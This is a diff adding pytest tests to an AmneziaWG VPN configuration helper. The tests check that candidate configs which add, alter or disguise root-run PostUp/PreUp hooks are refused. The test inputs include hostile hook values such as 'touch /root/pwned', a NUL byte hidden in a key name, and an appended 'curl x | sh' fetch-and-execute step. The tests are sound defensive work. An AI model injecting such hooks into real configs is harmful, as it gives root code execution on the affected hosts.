@@ -1791,3 +1791,110 @@ def test_socks5_set_password_input_is_capped(socks: SimpleNamespace) -> None:
     # Assert
     assert (code, message) == (EXIT_VALIDATION, "password input is too long")
     assert socks.run.calls == []
+
+
+# ── AWG [Interface] hooks are the operator's (audit Z08-001) ─────────────────
+
+LIVE_AWG = (
+    "[Interface]\n"
+    "PrivateKey = OLD\n"
+    "PostUp = sysctl -w net.ipv4.ip_forward=1; iptables -t nat -A POSTROUTING -s 198.51.100.0/24 -j MASQUERADE\n"
+    "PostDown = iptables -t nat -D POSTROUTING -s 198.51.100.0/24 -j MASQUERADE\n"
+)
+
+
+def _awg_live(awg: SimpleNamespace, text: str) -> None:
+    awg.h.CANONICAL_CONFIG.parent.mkdir(parents=True, exist_ok=True)
+    awg.h.CANONICAL_CONFIG.write_text(text, encoding="utf-8")
+
+
+# Invariant: a candidate that adds a hook awg-quick would run as root is refused
+# (exit 64) by apply AND validate, and the live config stays as it was — however
+# the hook is spelled, as long as awg-quick would still read it as one.
+@pytest.mark.parametrize(
+    "hook",
+    [
+        pytest.param("PostUp = touch /root/pwned\n", id="postup"),
+        pytest.param("PreUp=id\n", id="preup-no-spaces"),
+        pytest.param("  predown = id\n", id="lowercase-indented"),
+        pytest.param("POSTDOWN\t=\tid\r\n", id="uppercase-tab-crlf"),
+        pytest.param("Post\x00Up = id\n", id="nul-inside-key"),
+        pytest.param("SaveConfig = true\n", id="saveconfig"),
+        pytest.param("PostUp = id # with a comment\n", id="trailing-comment"),
+    ],
+)
+@pytest.mark.parametrize("action", ["apply", "validate"])
+def test_awg_refuses_a_new_hook(awg: SimpleNamespace, hook: str, action: str) -> None:
+    # Arrange
+    _awg_live(awg, "[Interface]\nPrivateKey = OLD\n")
+    awg.candidate.write_bytes(f"[interface]\nPrivateKey = NEW\n{hook}".encode())
+    err = io.StringIO()
+
+    # Act
+    rc = awg.h.main([action, str(awg.candidate)], stdout=io.StringIO(), stderr=err)
+
+    # Assert
+    assert rc == EXIT_VALIDATION
+    assert "PostUp" in err.getvalue() or "NUL" in err.getvalue()
+    assert awg.h.CANONICAL_CONFIG.read_text(encoding="utf-8") == "[Interface]\nPrivateKey = OLD\n"
+    assert not [c for c in awg.run.calls if c[:2] in (["awg", "syncconf"], ["awg-quick", "strip"])]
+
+
+# Invariant: the live config's own hooks are carried over (the bot copies
+# [Interface] verbatim) and the apply goes through; changing or dropping one is
+# refused.
+@pytest.mark.parametrize(
+    ("candidate", "rc"),
+    [
+        pytest.param(LIVE_AWG.replace("OLD", "NEW") + "\n[Peer]\nPublicKey = P\nAllowedIPs = 198.51.100.2/32\n", 0,
+                     id="same-hooks"),
+        pytest.param(LIVE_AWG.replace("PostUp = ", "PostUp   =   ").replace("\n", "\r\n"), 0, id="same-hooks-reformatted"),
+        pytest.param(LIVE_AWG.replace("MASQUERADE\nPostDown", "MASQUERADE; curl x | sh\nPostDown"), EXIT_VALIDATION,
+                     id="changed-hook"),
+        pytest.param("[Interface]\nPrivateKey = NEW\n", EXIT_VALIDATION, id="dropped-hooks"),
+    ],
+)
+def test_awg_hooks_must_match_the_live_config(awg: SimpleNamespace, candidate: str, rc: int) -> None:
+    # Arrange
+    _awg_live(awg, LIVE_AWG)
+    awg.candidate.write_text(candidate, encoding="utf-8", newline="")
+
+    # Act
+    got = awg.h.main(["apply", str(awg.candidate)], stdout=io.StringIO(), stderr=io.StringIO())
+
+    # Assert
+    assert got == rc
+    expected = candidate if rc == 0 else LIVE_AWG
+    assert awg.h.CANONICAL_CONFIG.read_bytes() == expected.encode()
+
+
+# Invariant: only what awg-quick acts on counts — a commented-out hook, or a
+# hook-named key outside [Interface], is no hook (awg-quick ignores both).
+def test_awg_hook_parser_follows_awg_quick(awg: SimpleNamespace) -> None:
+    # Arrange
+    text = (
+        b"# PostUp = id\n"
+        b"[Interface]\nPrivateKey = K # PostUp = id\n"
+        b"[Peer]\nPostUp = id\n"
+        b"[INTERFACE]\npostup=a=b\n"
+        b"[Interface]x\nPreUp = id\n"
+    )
+
+    # Act
+    hooks = awg.h.interface_hooks(text)
+
+    # Assert
+    assert hooks == [(b"postup", b"a=b")]
+
+
+# Invariant: with no live config at all, no hook is allowed.
+def test_awg_no_hook_without_a_live_config(awg: SimpleNamespace) -> None:
+    # Arrange
+    awg.candidate.write_text("[Interface]\nPrivateKey = NEW\nPostUp = id\n", encoding="utf-8")
+
+    # Act
+    code, message = _code(awg.h, lambda: awg.h.action_apply(str(awg.candidate)))
+
+    # Assert
+    assert code == EXIT_VALIDATION and "PostUp" in message
+    assert not awg.h.CANONICAL_CONFIG.exists()
